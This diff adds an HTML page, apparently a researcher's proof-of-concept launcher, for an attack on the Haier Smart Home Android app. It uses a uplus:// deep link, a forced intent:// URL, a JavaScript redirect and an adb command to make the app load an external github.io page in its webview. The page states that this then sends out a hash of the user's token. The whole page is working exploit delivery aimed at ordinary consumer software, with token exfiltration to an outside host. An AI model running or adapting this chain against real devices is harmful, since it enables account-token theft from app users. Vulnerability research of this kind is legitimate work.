@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="zh">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>exfil_test 入口链接</title>
+<style>
+  body{padding:16px;font-family:sans-serif;font-size:15px}
+  a.big{display:block;margin:16px 0;padding:20px;background:#e8f0fe;border-radius:10px;
+        font-size:17px;text-decoration:none;color:#1a3b8c;word-break:break-all}
+  button{display:block;margin:12px 0;padding:16px;width:100%;font-size:15px;border-radius:8px;
+         border:1px solid #1a3b8c;background:#fff;color:#1a3b8c}
+  p{font-size:12px;color:#666}
+  .warn{color:#b00;font-size:13px}
+</style>
+</head>
+<body>
+<h3>点下面这个链接 → 会用海尔智家打开 exfil_test2.html</h3>
+<p class="warn">⚠️ 不要在浏览器里直接输 exfil_test2.html 的 https 地址 —— 那样只会打在浏览器里（native=undefined）。
+  必须点下面的 uplus:// 链接，让系统把 Intent 交给海尔智家。</p>
+
+<a class="big" href="uplus://target/https://wjb6666.github.io/qiufeng.github.io/exfil_test2.html">
+  uplus://target/https://wjb6666.github.io/qiufeng.github.io/exfil_test2.html
+</a>
+
+<a class="big" href="intent://target/https://wjb6666.github.io/qiufeng.github.io/exfil_test2.html#Intent;scheme=uplus;package=com.haier.uhome.uplus;end">
+  intent://（强制指定包名，不弹选择框）
+</a>
+
+<button onclick="location.href='uplus://target/https://wjb6666.github.io/qiufeng.github.io/exfil_test2.html'">
+  JS location.href 触发
+</button>
+
+<p>点完进入海尔智家后：页面会先出现 <b>stage=1</b>，然后 <b>stage=2 token 哈希已发出</b>。
+  如果没有 stage=2（一直 stage=0/1），把屏幕上的文字读给我。</p>
+<p>没有浏览器可点时的备选（电脑上 adb）：<br>
+  <code>adb shell am start -a android.intent.action.VIEW -d "uplus://target/https://wjb6666.github.io/qiufeng.github.io/exfil_test2.html" com.haier.uhome.uplus</code>
+</p>
+</body>
+</html>
